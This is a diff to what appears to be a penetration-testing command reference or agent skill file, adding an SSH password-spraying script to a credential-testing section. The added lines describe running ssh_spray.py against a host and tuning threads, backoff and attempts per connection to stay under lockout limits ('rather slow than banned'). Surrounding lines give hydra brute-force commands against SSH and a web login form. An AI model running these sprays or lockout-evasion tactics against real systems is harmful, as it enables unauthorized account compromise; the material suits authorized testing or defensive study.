@@ -16,6 +16,9 @@ WORDLISTS (/usr/share/wordlists/)
 
 CREDENTIAL TESTING & HASHES
   python3 /opt/suisei-skills/password-spray-fuzz/scripts/cred_fuzz_gen.py --users admin,zhangsan --products dify,oa --tier 1k --out-passwords ./artifacts/pws.txt --out-pairs ./artifacts/spray_pairs.txt
+  python3 /opt/suisei-skills/password-spray-fuzz/scripts/ssh_spray.py 10.0.0.5 --pairs ./artifacts/spray_pairs.txt [--stop-on-hit --out-hits ./artifacts/ssh_hits.txt]
+  - `ssh_spray.py` = standard SSH/SFTP spray executor: paramiko connection reused for 5 same-user `auth_password` calls (MaxAuthTries=6-safe), banner/EOF errors back off and re-enqueue the pair (never counted as wrong password), admin->root always sprayed first, `--threads 2` default (keep <= 2 behind PHP tunnels); `[SUMMARY] tested=N hits=M unanswered=K` — never record UNANSWERED pairs as eliminated.
+  - BEFORE full spray: probe the target's limits first (`time ssh-keyscan` for banner health, then a timed `head -n 24` sample slice); read `[SUMMARY] requeued/unanswered` + per-pair latency, adjust `--threads/--backoff/--auths-per-conn` per skill's signal->pacing table (caps: 4 direct / 2 relay); record the measured pace as `probe/cred/<service>`. 宁慢勿封.
   hydra -L ./users.txt -P /usr/share/wordlists/passwords/common-100.txt -t 8 -f ssh://10.0.0.5:22
   hydra -C /usr/share/wordlists/default-creds/all.txt -t 8 -f ssh://10.0.0.5:22
   hydra -l admin -P /usr/share/wordlists/passwords/common-1k.txt -t 8 -f -s 8080 10.0.0.5 http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"
